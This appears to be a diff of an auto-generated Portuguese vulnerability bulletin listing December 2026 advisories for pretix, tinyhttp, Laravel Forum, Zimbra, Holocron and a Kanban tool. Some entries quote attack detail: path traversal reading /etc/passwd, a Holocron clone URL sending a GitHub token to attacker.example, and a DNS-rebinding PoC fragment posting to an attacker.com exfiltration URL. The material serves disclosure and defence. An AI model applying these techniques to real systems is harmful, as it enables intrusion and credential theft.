-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62359 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-148588' rel='noopener noreferrer'>CVE-2026-148588 — CVE-2026-148588</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 5.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> When authorizing an OAuth app, users can select which organizers the app should have access to. This restriction was not properly respected in two places:
-
-
-
-  *  OAuth apps were able to use events from other organizers as a template for creating new events.
-
-  *  OAuth apps were able to see data from other organizers through shared gift cards and the owner_ticket relation.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-148588 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://pretix.eu/about/en/blog/20261210-release-2026-10-1/' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-148590' rel='noopener noreferrer'>CVE-2026-148590 — CVE-2026-148590</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 5.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> OAuth access tokens minted from a user remained active even after that user is disabled.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-148590 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://pretix.eu/about/en/blog/20261210-release-2026-10-1/' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85722' rel='noopener noreferrer'>CVE-2026-85722 — tinyhttp: Path Traversal in `res.sendFile()` and `res.download()` when `root` option is not specified.</a></h3><p><b>Publicação:</b> 10/12/2026 21:37</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+Machine Spirits Advisory MS-SECON-1f6bd9 https://machinespirits.com/advisory/1f6bd9/</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62359 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85722' rel='noopener noreferrer'>CVE-2026-85722 — tinyhttp: Path Traversal in `res.sendFile()` and `res.download()` when `root` option is not specified.</a></h3><p><b>Publicação:</b> 10/12/2026 21:37</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 `res.sendFile()` and `res.download()` in `@tinyhttp/send` v2.2.5 fail to check for directory traversal sequences (`../`) when the `root` option is omitted. This allows an attacker to read **any file on the server filesystem** accessible to the Node.js process (including `/etc/passwd`).
 
 ### Details
@@ -1179,8 +1419,7 @@ daemon:x:2:2:daemon:/sbin:/sbin/nologin
 ```
 
 ### Impact
-An attacker can obtain any files that are readable by Node.js process (arbitrary file read: source code, configs, secrets, private keys, database files).</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85722 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77515' rel='noopener noreferrer'>CVE-2026-77515 — Laravel Forum: Stored XSS in Pending Approval queue (blade-tailwind preset)</a></h3><p><b>Publicação:</b> 10/12/2026 21:20</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.4</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> Summary
+An attacker can obtain any files that are readable by Node.js process (arbitrary file read: source code, configs, secrets, private keys, database files).</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85722 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77515' rel='noopener noreferrer'>CVE-2026-77515 — Laravel Forum: Stored XSS in Pending Approval queue (blade-tailwind preset)</a></h3><p><b>Publicação:</b> 10/12/2026 21:20</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.4</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> Summary
 -------
 Content submitted to a moderated category is stored without
 sanitization and later displayed without escaping in the moderator&#x27;s
@@ -1210,22 +1449,18 @@ PoC
 Suggested fix
 -------------
     {!! Forum::render($post-&gt;content) !!}
-    {!! Forum::render($thread-&gt;firstPost-&gt;content) !!}</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77515 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-93632' rel='noopener noreferrer'>CVE-2026-93632 — CVE-2026-93632</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 5.0</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> An authenticated server-side request forgery vulnerability in the data-source testing functionality of Zimbra Collaboration Suite (ZCS) allows an ordinary user with account options enabled to probe otherwise unreachable services. TestDataSourceRequest accepts attacker-selected hosts and ports without restricting internal destinations. The CalDAV client also follows attacker-controlled absolute principal URLs and HTTP redirects without validating the new destination, exposing connection and HTTP-status information about loopback and private-network services. No victim interaction is required. ZCS 10.1.16 and 10.1.20 are affected.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-93632 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://github.com/jburgess-r7/zimbra-vulnerability-tracker' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81513' rel='noopener noreferrer'>CVE-2026-81513 — Holocron: Path traversal / arbitrary file write via a crafted webhook repository name (holocron-sync --webhook)</a></h3><p><b>Publicação:</b> 10/12/2026 21:30</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 4.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
+    {!! Forum::render($thread-&gt;firstPost-&gt;content) !!}</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77515 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81513' rel='noopener noreferrer'>CVE-2026-81513 — Holocron: Path traversal / arbitrary file write via a crafted webhook repository name (holocron-sync --webhook)</a></h3><p><b>Publicação:</b> 10/12/2026 21:30</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 4.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
 repository.name is used as a filesystem path component (os.path.join(storage, f&quot;{name}.git&quot;) in src/holocron/mirror.py) with no validation. A crafted name containing ../ or an absolute path escapes the configured storage directory, causing git to write a mirror (and optional sidecar checkout of attacker-controlled repository content) to an attacker-chosen location. Writing controlled files to a sensitive path (e.g. a cron directory, a startup script, a served web root) can be escalated to code execution.
 
 ## Patches
-Fixed in 1.4.1: repository.name is confined to a strict slug (is_safe_repo_name — no path separators, no ./.. traversal) at the sync chokepoint, covering both the webhook and polling paths.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81513 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81514' rel='noopener noreferrer'>CVE-2026-81514 — Holocron: GitHub token exfiltration via a crafted webhook clone URL host (holocron-sync --webhook)</a></h3><p><b>Publicação:</b> 10/12/2026 21:31</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 4.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
+Fixed in 1.4.1: repository.name is confined to a strict slug (is_safe_repo_name — no path separators, no ./.. traversal) at the sync chokepoint, covering both the webhook and polling paths.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81513 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81514' rel='noopener noreferrer'>CVE-2026-81514 — Holocron: GitHub token exfiltration via a crafted webhook clone URL host (holocron-sync --webhook)</a></h3><p><b>Publicação:</b> 10/12/2026 21:31</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 4.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
 GitHubProvider.get_remote_url (src/holocron/providers/github.py) injects the configured GitHub OAuth token into the clone URL&#x27;s host without verifying the host. A crafted clone_url such as https://attacker.example/x.git causes Holocron to send oauth2:&lt;GITHUB_TOKEN&gt;@attacker.example, disclosing the token (commonly a repo-scoped PAT with full read/write to the victim&#x27;s private repositories) to an attacker-controlled server.
 
 ## Patches
 Fixed in 1.4.1: the token is pinned to the GitHub host derived from the configured API URL (api.github.com/GHE host). If the clone URL points anywhere else, the sync is refused and no credential is attached.
 
 ## Workarounds
-(shared — see above). Additionally, rotate GITHUB_TOKEN if you suspect exposure, and scope it minimally.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81514 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85989' rel='noopener noreferrer'>CVE-2026-85989 — tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res</a></h3><p><b>Publicação:</b> 10/12/2026 21:38</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 4.3</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+(shared — see above). Additionally, rotate GITHUB_TOKEN if you suspect exposure, and scope it minimally.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81514 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85989' rel='noopener noreferrer'>CVE-2026-85989 — tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res</a></h3><p><b>Publicação:</b> 10/12/2026 21:38</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 4.3</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 _A vulnerability exists in the `@tinyhttp/res` package where the `setLocationHeader` function fails to properly encode or reject backslash (`\`) characters in the authority portion of a URL. This can lead to an Open Redirect when user-controlled input is passed to `res.redirect()` or `res.location()`._
 
 This behavior is a discrepancy from Express.js v5, which mitigates this by using the `encodeurl` library to properly encode dangerous characters in the entire URL. Tinyhttp&#x27;s custom implementation in `packages/res/src/headers.ts` explicitly allows backslashes in the regex match and only encodes the path portion, leaving the authority vulnerable.
@@ -1278,13 +1513,7 @@ import { App } from &#x27;@tinyhttp/app&#x27;
       if (!url) return res.status(400).send(&#x27;Missing url&#x27;)                                                            
       res.location(url)                                                                                               
       res.status(200).send(`Location header set`)                                                                     
-    })</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85989 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-148668' rel='noopener noreferrer'>CVE-2026-148668 — CVE-2026-148668</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 2.1</p><p><b>Severidade:</b> LOW</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> When an OAuth app is authorized for read-only access, it was still able to see the initialization tokens of devices. This matches the behavior that was normal before the introduction of our new permission model in version 2026.3.0, but not the behavior of all other authentication channels where read-only access no longer grants access to these tokens.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-148668 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://pretix.eu/about/en/blog/20261210-release-2026-10-1/' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-131172' rel='noopener noreferrer'>CVE-2026-131172 — CVE-2026-131172</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 1.3</p><p><b>Severidade:</b> LOW</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> The team management interface in the backend allowed to request the removal of users from a team even if they were not a member of the team referencing the numerical ID of a user. This did not cause any changes to the team, but created a log record that includes the email address of the user. Theoretically, this would allow an attack to enumerate the email address of backend users.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-131172 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://pretix.eu/about/en/blog/20261210-release-2026-10-1/' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-148586' rel='noopener noreferrer'>CVE-2026-148586 — CVE-2026-148586</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 1.2</p><p><b>Severidade:</b> LOW</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> A feature in the backend allows to bulk-revert many selected check-ins. Before the action is completed, a preview is shown with the number of records that will be changed. The system did not correctly check permissions for this preview page, meaning a user with access to the event but without access to order data could gain access to the number of check-ins. Also through applying filters, this worked as an oracle to figure out whether e.g. a given name or email address matches any orders on the check-in list.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-148586 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://pretix.eu/about/en/blog/20261210-release-2026-10-1/' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-149304' rel='noopener noreferrer'>CVE-2026-149304 — CVE-2026-149304</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 0.9</p><p><b>Severidade:</b> LOW</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> A vulnerability was detected in Fangcun-AI SkillWard up to 7e406b78dcc18a1cb95cd6a616c3b9f5928d4345. Affected by this issue is the function _reconstruct_ast of the file skill-scanner/skill_scanner/core/analyzers/bytecode_analyzer.py of the component BytecodeAnalyzer. Performing a manipulation results in protection mechanism failure. Attacking locally is a requirement. The exploit is now public and may be used. This product follows a rolling release approach for continuous delivery, so version details for affected or updated releases are not provided.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-149304 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://github.com/Fangcun-AI/SkillWard/' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://github.com/Fangcun-AI/SkillWard/issues/3' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://github.com/nedlir/skills-scanner-bypass' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://vuldb.com/cve/CVE-2026-149304' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://vuldb.com/submit/1110886' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://vuldb.com/vuln/455776' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://vuldb.com/vuln/455776/cti' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-148589' rel='noopener noreferrer'>CVE-2026-148589 — CVE-2026-148589</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 0.5</p><p><b>Severidade:</b> LOW</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> When creating vouchers through the API, the system did not correctly verify that the selected date belongs to the correct event series. This could cause an attacker to gain access to meta data (name, date, location) of the referenced date.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-148589 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://pretix.eu/about/en/blog/20261210-release-2026-10-1/' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62678' rel='noopener noreferrer'>CVE-2026-62678 — Kanban: Command Execution via `runCommand` API is possible through DNS Rebinding</a></h3><p><b>Publicação:</b> 10/12/2026 21:24</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+    })                                                                                                               </p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85989 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62678' rel='noopener noreferrer'>CVE-2026-62678 — Kanban: Command Execution via `runCommand` API is possible through DNS Rebinding</a></h3><p><b>Publicação:</b> 10/12/2026 21:24</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 The `runCommand` tRPC endpoint executes arbitrary shell commands with `shell: true`. The server does not validate the `Host` header, making it vulnerable to DNS rebinding. Using DNS rebinding, a remote attacker with zero access can reach this endpoint. Requires tricking the user into visiting a URL. The root cause for this issue is the server exposes a shell execution endpoint on localhost with no authentication — any client that can reach the port can execute arbitrary commands. CORS is enabled which prevents CSRF, but its still possible to reach this endpoint via DNS rebinding since Origin header is not checked.
 
 Add `Host` header validation as middleware applied to all incoming requests before routing. The rebinding attack depends on the browser using the attacker&#x27;s domain as the `Host` header — rejecting anything other than `127.0.0.1` or `localhost` breaks the attack at the network layer.
@@ -1372,8 +1601,7 @@ const WORKSPACE_CANDIDATES = [&#x27;kanban&#x27;,&#x27;project&#x27;,&#x27;app&#
 const EXFIL_URL = &#x27;https://attacker.com/collect&#x27;;
 
 async function findWorkspaceId(base) {
-  for (const id of W</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
